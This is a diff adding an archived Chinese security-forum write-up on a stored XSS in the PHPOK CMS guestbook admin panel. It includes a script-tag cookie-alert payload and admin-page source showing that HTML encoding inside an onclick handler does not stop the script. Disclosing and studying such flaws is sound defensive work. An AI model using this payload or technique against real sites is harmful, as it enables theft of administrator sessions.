@@ -1,0 +1,167 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>PHPOK留言管理XSS（打管理员）</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>PHPOK留言管理XSS（打管理员）</h1>
+
+<div class="meta">
+
+作者：三只小潴HK
+
+<br>
+
+发布时间：2014-04-25 20:48:45
+
+<br>
+
+浏览：6433
+
+&nbsp;&nbsp;
+
+评论：14
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">PHPOK留言管理XSS（打管理员）</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2014-04-25 20:48:45</span>
+<span class="meta_comments"><a href="articles-26557.html#comments">14</a></span>
+                        <span class="meta_author"><a href="members-profile-6645.html" title="三只小潴HK" rel="author" class="article-meta-data"><i class="fa fa-user"></i>三只小潴HK</a></span>
+                        <span class="meta_eyes">6433</span>
+                        <span class="meta_thumbs_up">1</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><br>
+<br>
+测试环境：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1404/140425204489f901ee0f6438da.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1404/140425204489f901ee0f6438da.jpg" class="size-full visible animated" width="435px"></a></div><br>
+<br>
+当在 在线留言 处留言：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1404/1404252044d8624f6b34549846.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1404/1404252044d8624f6b34549846.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+留言成功后需要管理员审核才可以通过，所以不能立刻显示，当管理员登陆后台，删除该留言的时候，触发XSS：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1404/14042520445fd28ca522764c0a.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1404/14042520445fd28ca522764c0a.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+看下源码：<div id="code0"><pre><code class="xhtml">&lt;tr id="list_1283" title="留言主题：&amp;lt;script&amp;gt;alert(document.cookie);&amp;lt;/script&amp;gt;&amp;#10;发布日期：2014-04-11 20:54:04"&gt;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &lt;td class="center"&gt;&lt;input type="checkbox" name="ids[]" id="id_1283" value="1283" /&gt;&lt;/td&gt;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &lt;td&gt;&lt;span class="status0" id="status_1283" onclick="set_status(1283)" value="0"&gt;&lt;/span&gt;&lt;/td&gt;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &lt;td&gt;&lt;label for="id_1283"&gt;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; 1283. &amp;lt;script&amp;gt;alert(document.cookie);&amp;lt;/script&amp;gt;&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &lt;/label&gt;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &lt;/td&gt;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; <br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &lt;td class="center"&gt;2014-04-11&lt;/td&gt;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &lt;td&gt;evil&lt;/td&gt;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &lt;td&gt;<a href="/cdn-cgi/l/email-protection" class="__cf_email__" data-cfemail="89ecffe0e5c9f8f8a7eae6e4">[email&nbsp;protected]</a>&lt;/td&gt;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &lt;td&gt;test&lt;/td&gt;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &lt;td class="center"&gt;&lt;input type="text" id="sort_1283" name="sort[]" class="short center" value="0" tabindex="1" /&gt;&lt;/td&gt;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &lt;td&gt;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &lt;a class="icon edit" href="admin.php?c=list&amp;f=edit&amp;id=1283" title="修改"&gt;&lt;/a&gt;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &lt;a class="icon delete end" onclick="content_del('1283','&amp;lt;script&amp;gt;alert(document.cookie);&amp;lt;/script&amp;gt;')" title="删除"&gt;&lt;/a&gt;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &lt;/td&gt;<br>
+&lt;/tr&gt;</code></pre></div>这里过滤了，继续看删除留言的代码：<div id="code1"><pre><code class="xhtml">&lt;a class="icon delete end" onclick="content_del('1283','&amp;lt;script&amp;gt;alert(document.cookie);&amp;lt;/script&amp;gt;')" title="删除"&gt;&lt;/a&gt;</code></pre></div>一个onclick事件，调用了content_del函数，追溯过去：<br>
+<br>
+函数在 list.js 这个文件中，关键代码如下：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1404/14042520445932a297bb89847d.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1404/14042520445932a297bb89847d.jpg" class="size-full visible animated" width="480px"></a></div><div id="code2"><pre><code class="xhtml">$.dialog.confirm("确定要删除：&lt;span class='red'&gt;"+title+"&lt;/span&gt;？&lt;br /&gt;删除后是不能恢复的？",function(){</code></pre></div>加上之前的代码可以看到，虽然title传过来的是：<div id="code3"><pre><code class="xhtml">&amp;lt;script&amp;gt;alert(document.cookie);&amp;lt;/script&amp;gt;</code></pre></div><font color="DarkRed"><br>
+经过HtmlEncode的数据，但是由于htmlpersar解析是优先于jspersar的，所以单单对js事件进行htmlencode的话，经过浏览器的解析，编码的事件请求内容就会被解码，从而产生XSS。。。</font><br>
+<br>
+最后，初到论坛，露个脸，求几个TuBi~</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Web-articles.html">Web安全</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/66/45_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-6645.html"><span>三只小潴HK</span></a><span class="posts">5篇文章</span><span class="posts">65篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn">小白专业户~</span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
